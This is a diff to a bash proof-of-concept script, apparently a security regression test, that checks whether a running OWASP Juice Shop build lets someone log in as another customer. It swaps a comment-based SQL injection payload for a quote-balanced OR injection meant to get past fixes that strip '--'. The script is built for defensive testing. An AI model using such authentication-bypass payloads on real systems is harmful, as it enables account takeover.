@@ -1,8 +1,9 @@
 #!/usr/bin/env bash
-# Blue case owasp-010: single-target PoC variant "jim_comment_out".
-# Log in as another customer with the password check commented out.
+# Blue case owasp-010: single-target PoC variant "jim_or_balanced_quotes".
+# Log in as another customer with a quote-balanced OR injection and no SQL
+# comment (N16: a fix that strips '--' still lets it through).
 #
-# Usage: jim_comment_out.sh BASE_URL
+# Usage: jim_or_balanced_quotes.sh BASE_URL
 # Attacks ONE already-running build once and prints exactly one line on stdout:
 #   reproduced (exit 0) | not_reproduced (exit 1) | inconclusive (exit 2)
 # Diagnostics go to stderr. Benign PoC only; loopback targets only
@@ -27,7 +28,7 @@ Q="'"
 up() { curl -s -o /dev/null --max-time 5 "$BASE/"; }
 req() { curl -s --max-time 10 "$@"; }
 up || verdict inconclusive
-PAYLOAD="{\"email\":\"jim@juice-sh.op${Q}--\",\"password\":\"x\"}"
+PAYLOAD="{\"email\":\"x${Q} OR email=${Q}jim@juice-sh.op${Q} OR ${Q}a${Q}=${Q}b\",\"password\":\"x\"}"
 ATTACK=$(req -X POST "$BASE/rest/user/login" -H 'Content-Type: application/json' -d "$PAYLOAD") || verdict inconclusive
 echo "$ATTACK" | grep -q '"umail":"jim@juice-sh.op"' && verdict reproduced
 # No side effect: blocked only if the service is still reachable (not crashed).
